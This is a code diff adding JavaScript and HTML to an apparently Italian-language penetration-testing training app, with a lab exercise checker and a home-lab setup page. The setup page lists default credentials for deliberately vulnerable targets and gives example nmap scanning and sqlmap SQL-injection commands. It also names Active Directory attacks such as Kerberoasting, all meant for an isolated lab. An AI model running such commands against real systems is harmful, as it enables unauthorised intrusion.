+       ${l.auto?`<div class="mut" style="font-size:12.5px;margin-top:6px">Esegui i comandi dalla shell del Kali (<code>.\\lab.ps1 attack</code>). Sono comandi <b>reali</b> contro target reali; l'output mostrato nei passi è quello <b>atteso</b>.</div>`:`<div class="mut" style="font-size:12.5px;margin-top:6px">Setup manuale (VM/emulatore/cloud/hardware): vedi <b>Setup Lab</b> e <b>lab-setup.md</b>.</div>`}
+       <div class="row" style="margin-top:6px">
+         <button class="copy" onclick="navigator.clipboard&&navigator.clipboard.writeText(${JSON.stringify(l.setup)});this.textContent='Copiato ✓'">📋 Copia setup</button>
+         ${stop?`<button class="copy" onclick="navigator.clipboard&&navigator.clipboard.writeText('${stop}');this.textContent='Copiato ✓'">⏹ Copia stop</button>`:''}
+       </div>
+     </div>
+     <div class="row" style="margin-top:12px">
+       <button class="${blind?'':'pri'}" onclick="LB.mode='guide';labView()">📖 Con guida</button>
+       <button class="${blind?'pri':''}" onclick="LB.mode='blind';labView()">🔦 Al buio</button>
+     </div>
+   </div>
+   ${body}`;
+}
+function norm(s){return s.toLowerCase().replace(/\s+/g,' ').replace(/["']/g,'').trim();}
+function labResult(k,msg){const s=LABS[LB.i].steps[k];
+  document.getElementById('r'+k).innerHTML=`${msg}<div class="term" style="margin-top:8px"><span class="c">$ ${s.cmd||'(step concettuale)'}</span>\n<span class="mut"># output atteso del comando reale:</span>\n${s.out}</div>`;}
+function chk(k){
+  const s=LABS[LB.i].steps[k], v=norm(document.getElementById('c'+k).value); if(!v)return;
+  const exp=norm(s.cmd).split(' '), vt=new Set(v.split(' '));
+  const good = vt.has(exp[0]) && exp.filter(t=>vt.has(t)).length>=Math.ceil(exp.length*0.5);
+  labResult(k, good?`<div class="done">✅ Comando corretto!</div>`:`<div class="hint">⚠️ Non proprio — soluzione sotto.</div>`);
+}
+function rev(k){labResult(k,`<div class="mut">Soluzione:</div>`);}
+
+/* ---- Setup view ---- */
+function setup(){
+  setNav('nSetup');
+  app.innerHTML=`<h2>Setup del Home Lab</h2>
+   <div class="card"><p>I laboratori girano <b>davvero</b> su macchine reali in <b>rete isolata</b>, attaccando solo le macchine del lab. Una pagina web non può avviare VM/container da sola: lo fanno i file accanto all'app (<b>lab.ps1</b>, <b>docker-compose.yml</b>, <b>Dockerfile.attacker</b>, <b>Vagrantfile</b>, <b>lab-setup.md</b>).</p></div>
+   <div class="card"><h3 style="margin-top:0">🟢 Via 1 — Lab in container (facile, consigliata)</h3>
+     <p class="mut">Serve solo Docker Desktop. Nella cartella del progetto:</p>
+     <div class="term"><span class="c">.\lab.ps1 up      </span># avvia Kali attaccante + target
+<span class="c">.\lab.ps1 attack  </span># shell nel Kali: esegui qui i comandi reali
+<span class="c">.\lab.ps1 down    </span># ferma il lab</div>
+     <p class="mut" style="margin-top:8px">Dal Kali i target si chiamano per nome:</p>
+     <table class="kv" style="margin-top:6px">
+       <tr><td>metasploitable</td><td>FTP/SSH/HTTP/SMB/MySQL</td><td>msfadmin / msfadmin</td></tr>
+       <tr><td>dvwa</td><td>http://dvwa (host: :8081)</td><td>admin / password</td></tr>
+       <tr><td>mutillidae</td><td>http://mutillidae (host: :8083)</td><td>—</td></tr>
+       <tr><td>juice</td><td>http://juice:3000 (host: :8082)</td><td>—</td></tr>
+     </table>
+     <div class="term" style="margin-top:8px"><span class="c"># esempio reale dalla shell del Kali</span>
+nmap -sS -sV metasploitable
+sqlmap -u "http://mutillidae/index.php?page=user-info.php&username=1&password=1&user-info-php-submit-button=View" --batch --dbs</div>
+   </div>
+   <div class="card"><h3 style="margin-top:0">🟠 Via 2 — VM complete (VirtualBox + Vagrant)</h3>
+     <p class="mut">Per OS reali (OS discovery vero, sniffing MITM, exploit locali):</p>
+     <div class="term"><span class="c">vagrant up          </span># Kali 10.10.10.9 + Metasploitable3 10.10.10.12
+<span class="c">vagrant ssh attacker</span></div>
+     <ul class="mut" style="line-height:1.7;margin-top:8px">
+       <li><b>GOAD</b> (vagrant) per Active Directory: AS-REP, Kerberoast, spraying reali.</li>
+       <li><b>Windows eval VM</b> per System Hacking locale e analisi malware (snapshot!).</li>
+       <li><b>Android Studio AVD</b> per Mobile (ADB) · <b>vcan</b> su Linux per CAN · <b>Shodan</b>/cloud free-tier.</li>
+       <li><b>Wireless</b>: adattatore USB monitor-mode + tuo AP di test (hardware reale).</li>
+     </ul>
+     <p class="hint">Snapshot prima di ogni sessione · mai bridge verso la rete reale · malware solo in VM senza rete.</p>
+   </div>`;
+}
+
+refreshStat(); home();
+</script>
+</body>
+</html>
